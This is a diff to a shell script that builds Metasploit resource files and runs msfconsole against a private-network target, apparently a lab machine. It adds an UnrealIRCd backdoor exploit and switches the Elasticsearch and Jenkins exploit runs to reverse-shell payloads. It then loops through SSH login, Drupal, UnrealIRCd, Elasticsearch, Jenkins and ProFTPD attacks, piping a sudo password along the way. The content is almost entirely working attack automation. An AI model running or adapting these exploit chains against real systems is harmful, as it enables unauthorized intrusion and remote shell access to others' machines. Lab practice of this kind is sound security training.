@@ -23,6 +23,20 @@ sessions -l
 exit -y
 RC
 
+mkrc unreal <<'RC'
+setg ExitOnSession true
+setg RHOSTS 192.168.175.135
+setg LHOST 192.168.175.131
+setg LPORT 4444
+use exploit/unix/irc/unreal_ircd_3281_backdoor
+set PAYLOAD cmd/unix/reverse
+set RPORT 6697
+run
+sleep 15
+sessions -l
+exit -y
+RC
+
 mkrc proftpd <<'RC'
 setg ExitOnSession true
 setg RHOSTS 192.168.175.135
@@ -59,7 +73,7 @@ setg RHOSTS 192.168.175.135
 setg LHOST 192.168.175.131
 setg LPORT 4444
 use exploit/multi/elasticsearch/script_mvel_rce
-set PAYLOAD linux/x86/meterpreter/reverse_tcp
+set PAYLOAD cmd/unix/reverse
 set RPORT 9200
 run
 sleep 20
@@ -73,7 +87,7 @@ setg RHOSTS 192.168.175.135
 setg LHOST 192.168.175.131
 setg LPORT 4444
 use exploit/multi/http/jenkins_script_console
-set PAYLOAD linux/x86/meterpreter/reverse_tcp
+set PAYLOAD cmd/unix/reverse
 set RPORT 8080
 set TARGETURI /
 run
@@ -99,7 +113,7 @@ sessions -l
 exit -y
 RC
 
-for m in ssh_login proftpd drupal elastic jenkins tomcat; do
+for m in ssh_login drupal unreal elastic jenkins proftpd; do
   echo "=== 2.$m ==="
   echo kali | sudo -S timeout -k 15 150 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
   echo "msf_rc=$? ($m)"
